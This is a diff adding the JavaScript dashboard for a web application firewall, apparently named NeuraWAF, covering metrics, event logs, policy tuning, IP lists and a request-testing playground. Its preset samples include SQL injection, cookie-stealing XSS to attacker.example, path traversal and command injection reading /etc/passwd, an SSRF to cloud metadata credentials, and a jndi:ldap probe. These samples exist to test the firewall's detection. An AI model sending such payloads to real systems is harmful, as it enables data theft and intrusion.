@@ -1,0 +1,740 @@
+(() => {
+  "use strict";
+
+  const VIEW_META = {
+    overview: {
+      title: "Overview",
+      subtitle: "Real-time traffic protection & AI threat telemetry",
+    },
+    events: {
+      title: "Live Events",
+      subtitle: "Inspect recent requests, matched OWASP rules, and AI anomaly scores",
+    },
+    policy: {
+      title: "Policy & Access",
+      subtitle: "Tune live enforcement thresholds and manage IP blocklists/allowlists",
+    },
+    playground: {
+      title: "Threat Playground",
+      subtitle: "Dry-run HTTP requests through NeuraWAF's hybrid rule + AI engine",
+    },
+  };
+
+  const PRESETS = {
+    benign: {
+      method: "POST",
+      path: "/api/v1/orders",
+      query: "currency=USD",
+      user_agent: "Mozilla/5.0 (Macintosh; Intel Mac OS X 14_0)",
+      body: JSON.stringify({ item: "mechanical-keyboard", quantity: 1, notes: "standard shipping" }, null, 2),
+    },
+    sqli: {
+      method: "GET",
+      path: "/api/v1/users",
+      query: "id=1%27%20UNION%20SELECT%20username,password%20FROM%20information_schema.tables%20--%20",
+      user_agent: "Mozilla/5.0",
+      body: "",
+    },
+    xss: {
+      method: "POST",
+      path: "/api/v1/comments",
+      query: "",
+      user_agent: "Mozilla/5.0",
+      body: '<script>fetch("https://attacker.example/?c=" + document.cookie)</script>',
+    },
+    traversal: {
+      method: "GET",
+      path: "/files/%252e%252e%252f%252e%252e%252fetc/passwd",
+      query: "",
+      user_agent: "curl/8.5.0",
+      body: "",
+    },
+    cmdi: {
+      method: "POST",
+      path: "/api/v1/diagnostics/ping",
+      query: "host=127.0.0.1;cat%20/etc/passwd",
+      user_agent: "Mozilla/5.0",
+      body: "",
+    },
+    ssrf: {
+      method: "POST",
+      path: "/api/v1/webhooks/preview",
+      query: "",
+      user_agent: "Mozilla/5.0",
+      body: JSON.stringify({ url: "http://169.254.169.254/latest/meta-data/iam/security-credentials/" }),
+    },
+    zeroday: {
+      method: "POST",
+      path: "/a/b/c/d/e/f/g/h/i/j/k/probe",
+      query: "p=%24%7Bjndi%3Aldap%3A%2F%2Fevil.test%2Fx%7D%20%2F%2Acomment%2A%2F",
+      user_agent: "sqlmap/1.8",
+      body: "${jndi:ldap://evil.test/a} eval(base64_decode('aWQ=')) /* probe */",
+    },
+  };
+
+  const state = {
+    view: "overview",
+    decisionFilter: "",
+    searchQuery: "",
+    events: [],
+    policy: {
+      mode: "block",
+      block_threshold: 0.65,
+      rule_weight: 0.65,
+      ai_weight: 0.35,
+    },
+    ipLists: { blocklist: [], allowlist: [] },
+    activeDrawerEvent: null,
+    refreshTimer: null,
+    policyDirty: false,
+  };
+
+  const $ = (id) => document.getElementById(id);
+
+  function el(tag, className, text) {
+    const node = document.createElement(tag);
+    if (className) node.className = className;
+    if (text !== undefined && text !== null) node.textContent = String(text);
+    return node;
+  }
+
+  function showToast(message, isError = false) {
+    const region = $("toast-region");
+    const toast = el("div", isError ? "toast is-error" : "toast", message);
+    region.appendChild(toast);
+    setTimeout(() => {
+      toast.remove();
+    }, 3200);
+  }
+
+  const CATEGORY_LABELS = {
+    sql_injection: "SQL Injection",
+    xss: "XSS",
+    path_traversal: "Path Traversal",
+    command_injection: "Command Injection",
+    ssrf: "SSRF",
+    scanner_probe: "Scanner Probe",
+    statistical_anomaly: "Statistical Anomaly",
+    ai_semantic: "AI Semantic",
+  };
+
+  function formatCategory(cat) {
+    if (CATEGORY_LABELS[cat]) return CATEGORY_LABELS[cat];
+    return String(cat || "unknown")
+      .replace(/_/g, " ")
+      .replace(/\b\w/g, (m) => m.toUpperCase());
+  }
+
+  function formatTime(iso) {
+    try {
+      const d = new Date(iso);
+      return d.toLocaleTimeString([], { hour12: false, hour: "2-digit", minute: "2-digit", second: "2-digit" });
+    } catch {
+      return "—";
+    }
+  }
+
+  function decisionBadge(decision) {
+    const map = {
+      allow: { label: "Allow", cls: "badge badge-allow" },
+      block: { label: "Blocked", cls: "badge badge-block" },
+      monitor_flag: { label: "Monitor", cls: "badge badge-monitor" },
+      rate_limited: { label: "Rate Limit", cls: "badge badge-ratelimit" },
+    };
+    const info = map[decision] || { label: String(decision), cls: "badge" };
+    return el("span", info.cls, info.label);
+  }
+
+  function scoreBar(score) {
+    const wrap = el("div", "score-inline");
+    const track = el("div", "mini-bar");
+    const fill = el("div", "mini-bar-fill");
+    const pct = Math.max(0, Math.min(100, Math.round(score * 100)));
+    fill.style.width = `${pct}%`;
+    if (score >= 0.65) fill.classList.add("is-danger");
+    else if (score >= 0.3) fill.classList.add("is-warn");
+    track.appendChild(fill);
+    wrap.appendChild(track);
+    wrap.appendChild(el("span", "mono", score.toFixed(2)));
+    return wrap;
+  }
+
+  async function apiFetch(url, options = {}) {
+    const resp = await fetch(url, {
+      headers: { "Content-Type": "application/json", ...(options.headers || {}) },
+      ...options,
+    });
+    const data = await resp.json().catch(() => ({}));
+    if (!resp.ok) {
+      throw new Error(data.error || data.message || `Request failed (${resp.status})`);
+    }
+    return data;
+  }
+
+  function switchView(viewName) {
+    state.view = viewName;
+    document.querySelectorAll(".nav-item").forEach((btn) => {
+      btn.classList.toggle("is-active", btn.dataset.view === viewName);
+    });
+    document.querySelectorAll(".view").forEach((sec) => {
+      sec.classList.toggle("is-visible", sec.id === `view-${viewName}`);
+    });
+    const meta = VIEW_META[viewName] || VIEW_META.overview;
+    $("page-title").textContent = meta.title;
+    $("page-subtitle").textContent = meta.subtitle;
+    $("sidebar").classList.remove("is-open");
+  }
+
+  function renderHealthAndProfile(health, policyPayload, ipLists) {
+    $("sidebar-version").textContent = `v${health.version || "0.1.0"}`;
+    $("sidebar-analyzer").textContent = health.ai_analyzer || "local_statistical";
+    $("sidebar-upstream").textContent = health.upstream || "—";
+
+    const mode = (policyPayload.policy && policyPayload.policy.mode) || health.mode || "block";
+    const dot = $("status-dot");
+    dot.className = mode === "block" ? "status-dot is-ok" : "status-dot is-warn";
+    $("status-mode-label").textContent = mode === "block" ? "Active · Block Mode" : "Active · Monitor Mode";
+
+    const badge = $("profile-mode");
+    badge.className = mode === "block" ? "badge badge-allow" : "badge badge-monitor";
+    badge.textContent = mode === "block" ? "Block" : "Monitor";
+
+    const pol = policyPayload.policy || state.policy;
+    $("profile-threshold").textContent = Number(pol.block_threshold).toFixed(2);
+
+    const wSum = Math.max(0.0001, Number(pol.rule_weight) + Number(pol.ai_weight));
+    const rPct = Math.round((Number(pol.rule_weight) / wSum) * 100);
+    const aPct = 100 - rPct;
+    $("profile-weights").textContent = `${rPct}% Rules / ${aPct}% AI`;
+
+    $("profile-ip-counts").textContent = `${ipLists.blocklist.length} blocked · ${ipLists.allowlist.length} allowed`;
+
+    const rl = policyPayload.rate_limit;
+    if (rl && rl.enabled) {
+      $("profile-ratelimit").textContent = `${rl.requests_per_window} req / ${rl.window_secs}s`;
+    } else {
+      $("profile-ratelimit").textContent = "Disabled";
+    }
+  }
+
+  function renderMetrics(metrics) {
+    const total = Number(metrics.total_requests || 0);
+    const blocked = Number(metrics.blocked_requests || 0);
+    const allowed = Number(metrics.allowed_requests || 0);
+    const monitored = Number(metrics.monitored_flags || 0);
+    const rateLimited = Number(metrics.rate_limited_requests || 0);
+    const upstreamErrors = Number(metrics.upstream_errors || 0);
+    const latency = Number(metrics.avg_inspection_latency_us || 0);
+
+    $("kpi-total").textContent = total.toLocaleString();
+    $("kpi-blocked").textContent = blocked.toLocaleString();
+    $("kpi-allowed").textContent = allowed.toLocaleString();
+    $("kpi-latency").textContent = `${Math.round(latency).toLocaleString()} µs`;
+
+    const blockRate = total > 0 ? ((blocked / total) * 100).toFixed(1) : "0.0";
+    $("kpi-block-rate").textContent = `${blockRate}% block rate`;
+    $("kpi-rate-limited").textContent = `${rateLimited.toLocaleString()} rate limited`;
+    $("kpi-monitored").textContent = `${monitored.toLocaleString()} monitor flags`;
+    $("kpi-upstream-errors").textContent = `${upstreamErrors.toLocaleString()} upstream errors`;
+
+    // Threat category breakdown bars
+    const container = $("category-bars");
+    container.replaceChildren();
+    const entries = Object.entries(metrics.threats_by_category || {}).sort((a, b) => b[1] - a[1]);
+
+    if (entries.length === 0) {
+      container.appendChild(el("p", "empty-state", "No threats recorded yet."));
+      return;
+    }
+
+    const maxCount = Math.max(1, ...entries.map(([, c]) => Number(c)));
+    for (const [cat, count] of entries) {
+      const row = el("div", "cat-row");
+      const head = el("div", "cat-row-head");
+      head.appendChild(el("span", "cat-name", formatCategory(cat)));
+      head.appendChild(el("span", "cat-count mono", Number(count).toLocaleString()));
+      const track = el("div", "cat-track");
+      const fill = el("div", "cat-fill");
+      fill.style.width = `${Math.max(4, Math.round((Number(count) / maxCount) * 100))}%`;
+      track.appendChild(fill);
+      row.appendChild(head);
+      row.appendChild(track);
+      container.appendChild(row);
+    }
+  }
+
+  function buildEventRow(ev, detailed) {
+    const tr = el("tr", "is-clickable");
+    tr.addEventListener("click", () => openDrawer(ev));
+
+    tr.appendChild(el("td", "mono", formatTime(ev.timestamp)));
+
+    const pathTd = el("td");
+    const pathWrap = el("div", "path-cell");
+    pathWrap.appendChild(el("span", "method-tag", ev.method));
+    const fullPath = ev.query ? `${ev.path}?${ev.query}` : ev.path;
+    pathWrap.appendChild(el("span", "mono truncate", fullPath));
+    pathTd.appendChild(pathWrap);
+    tr.appendChild(pathTd);
+
+    tr.appendChild(el("td", "mono", ev.client_ip));
+
+    const scoreTd = el("td");
+    if (detailed) {
+      scoreTd.appendChild(
+        el(
+          "span",
+          "mono",
+          `${Number(ev.rule_score).toFixed(2)} / ${Number(ev.ai_score).toFixed(2)} / ${Number(ev.combined_score).toFixed(2)}`
+        )
+      );
+    } else {
+      scoreTd.appendChild(scoreBar(Number(ev.combined_score || 0)));
+    }
+    tr.appendChild(scoreTd);
+
+    const decTd = el("td");
+    decTd.appendChild(decisionBadge(ev.decision));
+    tr.appendChild(decTd);
+
+    tr.appendChild(el("td", "mono", `${Number(ev.latency_us || 0)} µs`));
+    return tr;
+  }
+
+  function renderEvents() {
+    $("nav-events-count").textContent = String(state.events.length);
+
+    // Overview latest 8
+    const overviewBody = $("overview-events-body");
+    overviewBody.replaceChildren();
+    const recent = state.events.slice(0, 8);
+    if (recent.length === 0) {
+      const tr = el("tr");
+      const td = el("td", "empty-cell", "No inspected requests yet. Send traffic or use the Threat Playground.");
+      td.colSpan = 6;
+      tr.appendChild(td);
+      overviewBody.appendChild(tr);
+    } else {
+      recent.forEach((ev) => overviewBody.appendChild(buildEventRow(ev, false)));
+    }
+
+    // Filtered live events table
+    const q = state.searchQuery.trim().toLowerCase();
+    const filtered = state.events.filter((ev) => {
+      if (state.decisionFilter && ev.decision !== state.decisionFilter) return false;
+      if (!q) return true;
+      const haystack = [
+        ev.request_id,
+        ev.client_ip,
+        ev.method,
+        ev.path,
+        ev.query || "",
+        ev.ai_reasoning || "",
+        ...(ev.findings || []).map((f) => `${f.rule_id} ${f.category}`),
+      ]
+        .join(" ")
+        .toLowerCase();
+      return haystack.includes(q);
+    });
+
+    const tableBody = $("events-table-body");
+    tableBody.replaceChildren();
+    if (filtered.length === 0) {
+      const tr = el("tr");
+      const td = el("td", "empty-cell", "No events match the current filter.");
+      td.colSpan = 6;
+      tr.appendChild(td);
+      tableBody.appendChild(tr);
+    } else {
+      filtered.forEach((ev) => tableBody.appendChild(buildEventRow(ev, true)));
+    }
+  }
+
+  function syncPolicyForm(policy) {
+    state.policy = { ...policy };
+    document.querySelectorAll("[data-mode]").forEach((btn) => {
+      btn.classList.toggle("is-active", btn.dataset.mode === policy.mode);
+    });
+    $("input-threshold").value = Number(policy.block_threshold).toFixed(2);
+    $("input-rule-weight").value = Number(policy.rule_weight).toFixed(2);
+    $("input-ai-weight").value = Number(policy.ai_weight).toFixed(2);
+    updatePolicyReadouts();
+    state.policyDirty = false;
+  }
+
+  function updatePolicyReadouts() {
+    const th = Number($("input-threshold").value);
+    const rw = Number($("input-rule-weight").value);
+    const aw = Number($("input-ai-weight").value);
+    $("readout-threshold").textContent = th.toFixed(2);
+    $("readout-rule-weight").textContent = rw.toFixed(2);
+    $("readout-ai-weight").textContent = aw.toFixed(2);
+    const sum = rw + aw;
+    if (sum <= 0) {
+      $("weight-ratio-hint").textContent = "At least one weight must be greater than 0.";
+    } else {
+      const rPct = Math.round((rw / sum) * 100);
+      $("weight-ratio-hint").textContent = `Effective blend: ${rPct}% OWASP Rules / ${100 - rPct}% AI Analyzer`;
+    }
+  }
+
+  function renderIpLists(ipLists) {
+    state.ipLists = ipLists;
+    $("count-blocklist").textContent = String(ipLists.blocklist.length);
+    $("count-allowlist").textContent = String(ipLists.allowlist.length);
+
+    const renderList = (ulId, listName, items, emptyText) => {
+      const ul = $(ulId);
+      ul.replaceChildren();
+      if (items.length === 0) {
+        ul.appendChild(el("li", "empty-item", emptyText));
+        return;
+      }
+      items.forEach((ip) => {
+        const li = el("li", "ip-entry");
+        li.appendChild(el("span", "mono", ip));
+        const btn = el("button", "ip-remove-btn", "Remove");
+        btn.type = "button";
+        btn.addEventListener("click", async () => {
+          try {
+            const updated = await apiFetch("/__neurawaf/api/ip-lists", {
+              method: "DELETE",
+              body: JSON.stringify({ ip, list: listName }),
+            });
+            renderIpLists(updated);
+            showToast(`Removed ${ip} from ${listName}`);
+          } catch (err) {
+            showToast(err.message, true);
+          }
+        });
+        li.appendChild(btn);
+        ul.appendChild(li);
+      });
+    };
+
+    renderList("list-blocklist", "blocklist", ipLists.blocklist, "No blocked IPs");
+    renderList("list-allowlist", "allowlist", ipLists.allowlist, "No allowlisted IPs");
+  }
+
+  function openDrawer(ev) {
+    state.activeDrawerEvent = ev;
+    $("drawer-req-id").textContent = ev.request_id;
+    const body = $("drawer-body");
+    body.replaceChildren();
+
+    const kv = el("div", "kv-grid");
+    const addKv = (k, v, mono = false) => {
+      kv.appendChild(el("span", "kv-key", k));
+      kv.appendChild(el("span", mono ? "kv-val mono" : "kv-val", v));
+    };
+
+    addKv("Timestamp", new Date(ev.timestamp).toISOString(), true);
+    addKv("Client IP", ev.client_ip, true);
+    addKv("Method", ev.method, true);
+    addKv("Path", ev.query ? `${ev.path}?${ev.query}` : ev.path, true);
+    addKv("Decision", ev.decision.toUpperCase(), true);
+    addKv(
+      "Scores",
+      `Combined ${Number(ev.combined_score).toFixed(2)} · Rule ${Number(ev.rule_score).toFixed(2)} · AI ${Number(ev.ai_score).toFixed(2)}`,
+      true
+    );
+    addKv("Latency", `${ev.latency_us} µs`, true);
+    body.appendChild(kv);
+
+    const aiBlock = el("div", "result-block");
+    aiBlock.appendChild(el("h3", null, "AI Reasoning & Signals"));
+    aiBlock.appendChild(el("p", "reasoning-text", ev.ai_reasoning || "—"));
+    if (ev.ai_signals && ev.ai_signals.length > 0) {
+      const tags = el("div", "signal-tags");
+      ev.ai_signals.forEach((s) => tags.appendChild(el("span", "signal-tag", s)));
+      aiBlock.appendChild(tags);
+    }
+    body.appendChild(aiBlock);
+
+    const fBlock = el("div", "result-block");
+    fBlock.appendChild(el("h3", null, `Matched OWASP Rules (${(ev.findings || []).length})`));
+    const fList = el("div", "findings-list");
+    if (!ev.findings || ev.findings.length === 0) {
+      fList.appendChild(el("p", "empty-item", "No signature rules matched."));
+    } else {
+      ev.findings.forEach((f) => {
+        const item = el("div", "finding-item");
+        const head = el("div", "finding-head");
+        head.appendChild(el("span", "finding-rule", `${f.rule_id} · ${formatCategory(f.category)}`));
+        head.appendChild(el("span", "mono panel-meta", `${f.location} (${Number(f.severity).toFixed(2)})`));
+        item.appendChild(head);
+        item.appendChild(el("p", "finding-desc", f.description));
+        fList.appendChild(item);
+      });
+    }
+    fBlock.appendChild(fList);
+    body.appendChild(fBlock);
+
+    $("drawer-backdrop").classList.remove("is-hidden");
+    $("event-drawer").classList.add("is-open");
+    $("event-drawer").setAttribute("aria-hidden", "false");
+  }
+
+  function closeDrawer() {
+    state.activeDrawerEvent = null;
+    $("drawer-backdrop").classList.add("is-hidden");
+    $("event-drawer").classList.remove("is-open");
+    $("event-drawer").setAttribute("aria-hidden", "true");
+  }
+
+  function renderPlaygroundVerdict(verdict) {
+    $("pg-empty").classList.add("is-hidden");
+    $("pg-results").classList.remove("is-hidden");
+    $("pg-latency").textContent = `${verdict.latency_us} µs`;
+
+    const banner = $("pg-verdict-banner");
+    banner.className = "verdict-banner";
+    if (verdict.decision === "block") banner.classList.add("is-block");
+    else if (verdict.decision === "monitor_flag") banner.classList.add("is-monitor");
+
+    $("pg-decision").textContent = String(verdict.decision).replace(/_/g, " ").toUpperCase();
+    $("pg-combined-score").textContent = Number(verdict.combined_score).toFixed(2);
+
+    const rScore = Number(verdict.rule_score || 0);
+    const aScore = Number(verdict.ai_score || 0);
+    $("pg-rule-score").textContent = rScore.toFixed(2);
+    $("pg-ai-score").textContent = aScore.toFixed(2);
+    $("pg-ai-name").textContent = (verdict.ai_assessment && verdict.ai_assessment.analyzer) || "ai";
+    $("pg-rule-bar").style.width = `${Math.round(rScore * 100)}%`;
+    $("pg-ai-bar").style.width = `${Math.round(aScore * 100)}%`;
+
+    $("pg-ai-reasoning").textContent = (verdict.ai_assessment && verdict.ai_assessment.reasoning) || "—";
+
+    const signals = $("pg-ai-signals");
+    signals.replaceChildren();
+    const sigList = (verdict.ai_assessment && verdict.ai_assessment.signals) || [];
+    if (sigList.length === 0) {
+      signals.appendChild(el("span", "signal-tag", "baseline_normal"));
+    } else {
+      sigList.forEach((s) => signals.appendChild(el("span", "signal-tag", s)));
+    }
+
+    const findingsList = $("pg-findings-list");
+    findingsList.replaceChildren();
+    const findings = verdict.findings || [];
+    if (findings.length === 0) {
+      findingsList.appendChild(el("p", "empty-item", "No OWASP signature rules matched."));
+    } else {
+      findings.forEach((f) => {
+        const item = el("div", "finding-item");
+        const head = el("div", "finding-head");
+        head.appendChild(el("span", "finding-rule", `${f.rule_id} · ${formatCategory(f.category)}`));
+        head.appendChild(el("span", "mono panel-meta", `${f.location} (${Number(f.severity).toFixed(2)})`));
+        item.appendChild(head);
+        item.appendChild(el("p", "finding-desc", f.description));
+        findingsList.appendChild(item);
+      });
+    }
+  }
+
+  async function refreshAll(forcePolicySync = false) {
+    try {
+      const snapshot = await apiFetch("/__neurawaf/api/overview");
+      const health = snapshot.health || {};
+      const metrics = snapshot.metrics || {};
+      const policyPayload = {
+        policy: snapshot.policy,
+        rate_limit: snapshot.rate_limit,
+      };
+      const ipLists = snapshot.ip_lists || { blocklist: [], allowlist: [] };
+
+      state.events = Array.isArray(snapshot.events) ? snapshot.events : [];
+      renderHealthAndProfile(health, policyPayload, ipLists);
+      renderMetrics(metrics);
+      renderEvents();
+      renderIpLists(ipLists);
+      if (forcePolicySync || !state.policyDirty) {
+        syncPolicyForm(policyPayload.policy);
+      }
+    } catch (err) {
+      $("status-dot").className = "status-dot is-err";
+      $("status-mode-label").textContent = "Disconnected";
+      console.error("Failed refreshing control plane:", err);
+    }
+  }
+
+  function bindEvents() {
+    document.querySelectorAll(".nav-item").forEach((btn) => {
+      btn.addEventListener("click", () => switchView(btn.dataset.view));
+    });
+
+    $("btn-menu").addEventListener("click", () => {
+      $("sidebar").classList.toggle("is-open");
+    });
+
+    $("btn-jump-policy").addEventListener("click", () => switchView("policy"));
+    $("btn-jump-events").addEventListener("click", () => switchView("events"));
+    $("btn-refresh").addEventListener("click", () => refreshAll(true));
+
+    $("toggle-autorefresh").addEventListener("change", (e) => {
+      if (e.target.checked) startAutoRefresh();
+      else stopAutoRefresh();
+    });
+
+    // Events filtering
+    document.querySelectorAll("#events-filter-group .seg-btn").forEach((btn) => {
+      btn.addEventListener("click", () => {
+        document.querySelectorAll("#events-filter-group .seg-btn").forEach((b) => b.classList.remove("is-active"));
+        btn.classList.add("is-active");
+        state.decisionFilter = btn.dataset.decision || "";
+        renderEvents();
+      });
+    });
+
+    $("events-search").addEventListener("input", (e) => {
+      state.searchQuery = e.target.value;
+      renderEvents();
+    });
+
+    $("btn-clear-events").addEventListener("click", async () => {
+      try {
+        await apiFetch("/__neurawaf/api/events", { method: "DELETE" });
+        state.events = [];
+        renderEvents();
+        showToast("Event log cleared");
+      } catch (err) {
+        showToast(err.message, true);
+      }
+    });
+
+    // Policy controls
+    document.querySelectorAll("[data-mode]").forEach((btn) => {
+      btn.addEventListener("click", () => {
+        document.querySelectorAll("[data-mode]").forEach((b) => b.classList.remove("is-active"));
+        btn.classList.add("is-active");
+        state.policy.mode = btn.dataset.mode;
+        state.policyDirty = true;
+      });
+    });
+
+    ["input-threshold", "input-rule-weight", "input-ai-weight"].forEach((id) => {
+      $(id).addEventListener("input", () => {
+        state.policyDirty = true;
+        updatePolicyReadouts();
+      });
+    });
+
+    $("btn-reset-policy").addEventListener("click", () => refreshAll(true));
+
+    $("policy-form").addEventListener("submit", async (e) => {
+      e.preventDefault();
+      const payload = {
+        mode: state.policy.mode,
+        block_threshold: Number($("input-threshold").value),
+        rule_weight: Number($("input-rule-weight").value),
+        ai_weight: Number($("input-ai-weight").value),
+      };
+      try {
+        const updated = await apiFetch("/__neurawaf/api/policy", {
+          method: "PUT",
+          body: JSON.stringify(payload),
+        });
+        syncPolicyForm(updated.policy);
+        showToast("Runtime policy updated");
+        refreshAll(false);
+      } catch (err) {
+        showToast(err.message, true);
+      }
+    });
+
+    // IP Access Control
+    $("ip-form").addEventListener("submit", async (e) => {
+      e.preventDefault();
+      const ip = $("input-ip").value.trim();
+      const list = $("select-ip-list").value;
+      if (!ip) return;
+      try {
+        const updated = await apiFetch("/__neurawaf/api/ip-lists", {
+          method: "POST",
+          body: JSON.stringify({ ip, list }),
+        });
+        $("input-ip").value = "";
+        renderIpLists(updated);
+        showToast(`Added ${ip} to ${list}`);
+        refreshAll(false);
+      } catch (err) {
+        showToast(err.message, true);
+      }
+    });
+
+    // Playground presets & submit
+    document.querySelectorAll(".preset-btn").forEach((btn) => {
+      btn.addEventListener("click", () => {
+        const preset = PRESETS[btn.dataset.preset];
+        if (!preset) return;
+        $("pg-method").value = preset.method;
+        $("pg-path").value = preset.path;
+        $("pg-query").value = preset.query;
+        $("pg-ua").value = preset.user_agent;
+        $("pg-body").value = preset.body;
+      });
+    });
+
+    $("playground-form").addEventListener("submit", async (e) => {
+      e.preventDefault();
+      const payload = {
+        method: $("pg-method").value,
+        path: $("pg-path").value.trim() || "/",
+        query: $("pg-query").value.trim() || null,
+        user_agent: $("pg-ua").value.trim() || null,
+        body: $("pg-body").value,
+      };
+      try {
+        const verdict = await apiFetch("/__neurawaf/api/inspect", {
+          method: "POST",
+          body: JSON.stringify(payload),
+        });
+        renderPlaygroundVerdict(verdict);
+      } catch (err) {
+        showToast(err.message, true);
+      }
+    });
+
+    // Drawer controls
+    $("btn-close-drawer").addEventListener("click", closeDrawer);
+    $("drawer-backdrop").addEventListener("click", closeDrawer);
+    $("btn-drawer-block-ip").addEventListener("click", async () => {
+      if (!state.activeDrawerEvent) return;
+      const ip = state.activeDrawerEvent.client_ip;
+      try {
+        const updated = await apiFetch("/__neurawaf/api/ip-lists", {
+          method: "POST",
+          body: JSON.stringify({ ip, list: "blocklist" }),
+        });
+        renderIpLists(updated);
+        closeDrawer();
+        showToast(`Blocked IP ${ip}`);
+        refreshAll(false);
+      } catch (err) {
+        showToast(err.message, true);
+      }
+    });
+  }
+
+  function startAutoRefresh() {
+    stopAutoRefresh();
+    state.refreshTimer = setInterval(() => {
+      if (document.visibilityState === "visible") {
+        refreshAll(false);
+      }
+    }, 5000);
+  }
+
+  function stopAutoRefresh() {
+    if (state.refreshTimer) {
+      clearInterval(state.refreshTimer);
+      state.refreshTimer = null;
+    }
+  }
+
+  document.addEventListener("DOMContentLoaded", () => {
+    bindEvents();
+    refreshAll(true);
+    startAutoRefresh();
+  });
+})();
